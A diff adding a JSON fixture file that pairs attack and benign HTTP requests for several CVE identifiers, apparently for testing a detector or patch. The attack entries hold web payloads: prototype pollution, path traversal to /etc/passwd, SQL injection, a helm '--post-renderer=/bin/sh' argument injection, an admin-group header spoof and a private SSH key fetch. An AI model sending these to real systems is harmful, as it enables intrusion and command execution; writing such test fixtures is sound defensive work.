@@ -1,0 +1,167 @@
+[
+  {
+    "id": "CVE-2026-157897",
+    "cases": {
+      "attack": {
+        "method": "POST",
+        "url": "/api/v2.1/doc/abc",
+        "body": "{\"operations\":[{\"type\":\"set_node\",\"path\":[\"__proto__\",\"isAdmin\"],\"properties\":{}}]}",
+        "headers": {}
+      },
+      "normal": {
+        "method": "POST",
+        "url": "/api/v2.1/doc/abc",
+        "body": "{\"operations\":[{\"type\":\"set_node\",\"path\":[\"data\",\"title\"],\"properties\":{\"text\":\"hi\"}}]}",
+        "headers": {}
+      }
+    }
+  },
+  {
+    "id": "CVE-2026-159152",
+    "cases": {
+      "attack": {
+        "method": "POST",
+        "url": "/admin-servers.php?ssh=key_priv",
+        "body": "module_name=fmDNS&module_type=CLIENT&compress=0",
+        "headers": {
+          "AUTHKEY": "default"
+        }
+      },
+      "normal": {
+        "method": "POST",
+        "url": "/admin-servers.php?ssh=key_pub",
+        "body": "module_name=fmDNS&module_type=CLIENT&compress=0",
+        "headers": {
+          "AUTHKEY": "default"
+        }
+      }
+    }
+  },
+  {
+    "id": "CVE-2026-159153",
+    "cases": {
+      "attack": {
+        "method": "GET",
+        "url": "/resources/photos/..%2f..%2fetc/passwd",
+        "body": null,
+        "headers": {}
+      },
+      "normal": {
+        "method": "GET",
+        "url": "/resources/photos/vacation.jpg",
+        "body": null,
+        "headers": {}
+      }
+    }
+  },
+  {
+    "id": "CVE-2026-159174",
+    "cases": {
+      "attack": {
+        "method": "GET",
+        "url": "/raw/..%2f..%2fetc/passwd",
+        "body": null,
+        "headers": {}
+      },
+      "normal": {
+        "method": "GET",
+        "url": "/raw/report.txt",
+        "body": null,
+        "headers": {}
+      }
+    }
+  },
+  {
+    "id": "CVE-2026-159443",
+    "cases": {
+      "attack": {
+        "method": "POST",
+        "url": "/admin-servers.php?addserial",
+        "body": "module_name=fmDNS&module_type=CLIENT&update_from_client=1&server_status%3d%27active%27%2cserver_version%3d(SELECT/**/1)&server_os_distro=x",
+        "headers": {
+          "AUTHKEY": "default"
+        }
+      },
+      "normal": {
+        "method": "POST",
+        "url": "/admin-servers.php?addserial",
+        "body": "module_name=fmDNS&module_type=CLIENT&server_name=ns1&server_status=disabled",
+        "headers": {
+          "AUTHKEY": "default"
+        }
+      }
+    }
+  },
+  {
+    "id": "CVE-2026-159564",
+    "cases": {
+      "attack": {
+        "method": "POST",
+        "url": "/application.ApplicationService/GetManifestsWithFiles",
+        "body": "{\"helmCharts\":[{\"name\":\"test\",\"releaseName\":\"--post-renderer=/bin/sh\",\"nameTemplate\":\"test\"}]}",
+        "headers": {}
+      },
+      "normal": {
+        "method": "POST",
+        "url": "/application.ApplicationService/GetManifestsWithFiles",
+        "body": "{\"helmCharts\":[{\"name\":\"test\",\"releaseName\":\"my-release\"}]}",
+        "headers": {}
+      }
+    }
+  },
+  {
+    "id": "CVE-2026-159177",
+    "cases": {
+      "attack": {
+        "method": "GET",
+        "url": "/public/..;/admin",
+        "body": null,
+        "headers": {}
+      },
+      "normal": {
+        "method": "GET",
+        "url": "/public/index.html",
+        "body": null,
+        "headers": {}
+      }
+    }
+  },
+  {
+    "id": "CVE-2026-159571",
+    "cases": {
+      "attack": {
+        "method": "GET",
+        "url": "/api/v1/applications",
+        "body": null,
+        "headers": {
+          "Argocd-User-Groups": "admin"
+        }
+      },
+      "normal": {
+        "method": "GET",
+        "url": "/api/v1/applications",
+        "body": null,
+        "headers": {
+          "Authorization": "Bearer token"
+        }
+      }
+    }
+  },
+  {
+    "id": "CVE-2026-159169",
+    "cases": {
+      "attack": {
+        "method": "GET",
+        "url": "/items/test?fields=*&alias[*]=x",
+        "body": null,
+        "headers": {}
+      },
+      "normal": {
+        "method": "GET",
+        "url": "/items/test?fields=id,name&alias[x]=y",
+        "body": null,
+        "headers": {}
+      }
+    }
+  }
+]
